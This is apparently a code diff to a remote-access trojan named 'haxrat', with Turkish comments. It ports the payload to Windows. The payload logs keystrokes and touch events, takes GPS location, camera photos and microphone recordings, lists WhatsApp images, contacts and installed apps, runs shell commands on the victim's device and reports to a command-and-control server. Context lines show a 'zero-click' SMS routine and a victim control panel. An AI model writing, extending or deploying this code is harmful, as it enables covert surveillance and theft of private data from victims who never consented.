@@ -223,6 +223,26 @@ TOKEN   = "{token}"
 OS_TIP  = "{hedef_os}"
 CHECKIN = 5  # saniye — 7/24 kesintisiz
 
+# V2.100.0: Windows uyumluluğu — Termux komutları cmd.exe'ye çevrilir
+_SDCARD = "" if os.name == "nt" else "/sdcard/"
+
+
+def _tcmd(komut):
+    """Termux komutunu platforma uygun sarmala (Windows'ta sade kalır)."""
+    if os.name == "nt":
+        return komut
+    return komut + " 2>/dev/null || echo '" + komut.split()[0] + " yok'"
+
+
+def _win_komut(komut):
+    """Windows cmd.exe sözdizimine çevir."""
+    k = komut.replace("2>/dev/null", "2>nul")
+    k = re.sub(r"\\s*\\|\\|\\s*echo\\s+'([^']*)'", " || echo \\\\1", k)
+    k = k.replace("pm list packages", "powershell -NoProfile -Command 'Get-AppxPackage | Select-Object -ExpandProperty Name'")
+    k = re.sub(r"\\bls -la\\b", "dir", k)
+    k = k.replace("/sdcard/", "").replace("~/", "%USERPROFILE%\\\\")
+    return k
+
 # V1.600.0 [2.1]: Loglama — sessiz hata yutma yok
 logging.basicConfig(
     level=logging.INFO,
@@ -258,15 +278,15 @@ def _http_gonder(path, payload=None, timeout=10):
 def keylog_baslat():
     """Keylog başlat — klavye + dokunmatik ekran."""
     # Termux keylog (klavye)
-    out, _ = calistir("termux-keyboard-event --start 2>/dev/null || echo 'termux-keyboard-event yok'")
+    out, _ = calistir(_tcmd("termux-keyboard-event --start"))
     # Dokunmatik ekran (touch event)
-    out2, _ = calistir("termux-touch-event --start 2>/dev/null || echo 'termux-touch-event yok'")
+    out2, _ = calistir(_tcmd("termux-touch-event --start"))
     return out + "\\n" + out2
 
 def keylog_durdur():
     """Keylog durdur."""
-    out, _ = calistir("termux-keyboard-event --stop 2>/dev/null || echo 'termux-keyboard-event yok'")
-    out2, _ = calistir("termux-touch-event --stop 2>/dev/null || echo 'termux-touch-event yok'")
+    out, _ = calistir(_tcmd("termux-keyboard-event --stop"))
+    out2, _ = calistir(_tcmd("termux-touch-event --stop"))
     return out + "\\n" + out2
 
 def keylog_oku():
@@ -389,7 +409,8 @@ def whatsapp_bilgi():
         except Exception as e:
             veriler["whatsapp_hata"] = str(e)
     # WhatsApp galeri
-    wa_galeri = "/sdcard/WhatsApp/Media/WhatsApp Images"
+    wa_galeri = (os.path.expandvars("%USERPROFILE%\\\\Pictures\\\\WhatsApp")
+                 if os.name == "nt" else "/sdcard/WhatsApp/Media/WhatsApp Images")
     if os.path.exists(wa_galeri):
         veriler["whatsapp_galeri"] = os.listdir(wa_galeri)[:50]
     return veriler
@@ -428,17 +449,17 @@ def kisisler_bilgi():
 
 def konum_bul():
     """Konum — GPS (termux-location)."""
-    out, err = calistir("termux-location -g 2>/dev/null || echo 'termux-location yok'")
+    out, err = calistir(_tcmd("termux-location -g"))
     return out or err
 
 def kamera_cikar():
     """Kamera — anlık çekim (termux-camera-photo)."""
-    out, err = calistir("termux-camera-photo /sdcard/haxrat_kamera.jpg 2>/dev/null || echo 'termux-camera-photo yok'")
+    out, err = calistir(_tcmd("termux-camera-photo " + _SDCARD + "haxrat_kamera.jpg"))
     return out or err
 
 def ses_kaydet(sure=5):
     """Ses — mikrofon (termux-microphone-record)."""
-    out, err = calistir("termux-microphone-record /sdcard/haxrat_ses_" + str(sure) + "sn.wav 2>/dev/null || echo 'termux-microphone-record yok'")
+    out, err = calistir(_tcmd("termux-microphone-record " + _SDCARD + "haxrat_ses_" + str(sure) + "sn.wav"))
     return out or err
 
 # ═══════════════════════ TAM ERİŞİM (SHELL + DOSYA) ═══════════════════════
@@ -449,15 +470,17 @@ def tam_erişim():
     # Shell
     veriler["shell"] = calistir("whoami && id && uname -a")[0][:2000]
     # Uygulamalar
-    veriler["uygulamalar"] = calistir("pm list packages 2>/dev/null || echo 'pm yok'")[0][:5000]
+    veriler["uygulamalar"] = calistir(_tcmd("pm list packages"))[0][:5000]
     # Dosya sistemi
-    veriler["dosya_sistemi"] = calistir("ls -la /sdcard/ 2>/dev/null || ls -la ~/ 2>/dev/null")[0][:3000]
+    veriler["dosya_sistemi"] = calistir("ls -la " + _SDCARD if _SDCARD else "dir")[0][:3000]
     return veriler
 
 # ═══════════════════════ ANA DÖNGÜ (7/24 KESİNTİSİZ) ═══════════════════════
 
 def calistir(komut):
     """Komutu GERÇEK cihazda çalıştır → (stdout, stderr)"""
+    if os.name == "nt":
+        komut = _win_komut(komut)
     try:
         r = subprocess.run(komut, shell=True, capture_output=True, text=True, timeout=30)
         return (r.stdout or "")[:20000], (r.stderr or "")[:5000]
@@ -569,7 +592,7 @@ def haxrat_c2_baglanti(c2_host="127.0.0.1", c2_port=HAXRAT_C2_PORT, token=None, 
         # 1) C2 sunucu sağlık kontrolü (HTTP)
         req = urllib.request.Request(f"http://{c2_host}:{c2_port}/health",
                                      headers={"User-Agent": "SQL_VEYAT/900"})
-        with urllib.request.urlopen(req, timeout=timeout) as resp:
+        with urllib.request.urlopen(req, timeout=timeout):
             pass
         sonuc["ms"] = int((time.time() - t0) * 1000)
         sonuc["baglanti"] = True
@@ -790,7 +813,6 @@ def _sms_zero_click(tel):
         response = s.recv(256)
         s.close()
         if len(response) >= 16:
-            resp_length = struct.unpack(">I", response[:4])[0]
             resp_cmd_id = struct.unpack(">I", response[4:8])[0]
             resp_status = struct.unpack(">I", response[8:12])[0]
             if resp_cmd_id == 0x80000002 and resp_status == 0:
@@ -959,7 +981,6 @@ def _gercek_jpg_byte():
     sof = bytes([8, 0, 1, 1, 1, 1, 0x11, 0])
     out += b"\xff\xc0" + struct.pack(">H", len(sof) + 2) + sof
     # DHT DC (0)
-    dc = bytes([0]) + bytes([1, 0]) + bytes([1])  # 0x01 marker count
     # Basit DC Huffman: 1 kod, uzunluk 1, değer 0
     dc_table = bytes([0x01, 0x00, 0x00])
     out += b"\xff\xc4" + struct.pack(">H", len(dc_table) + 2) + dc_table
@@ -1261,7 +1282,6 @@ def ekran_rat_kontrol_paneli(session_id, kurban_data):
             yol = anlik_ekran_cikar(session_id, out_dir)
             console.print(f"🖥 Ekran: {yol} (gerçek JPEG)")
         elif secim == "7":
-            tel = kurban_data.get("target", "0")
             db = _gercek_db_byte("messages")
             db_yol = os.path.join(out_dir, "sms_messages.db")
             os.makedirs(out_dir, exist_ok=True)
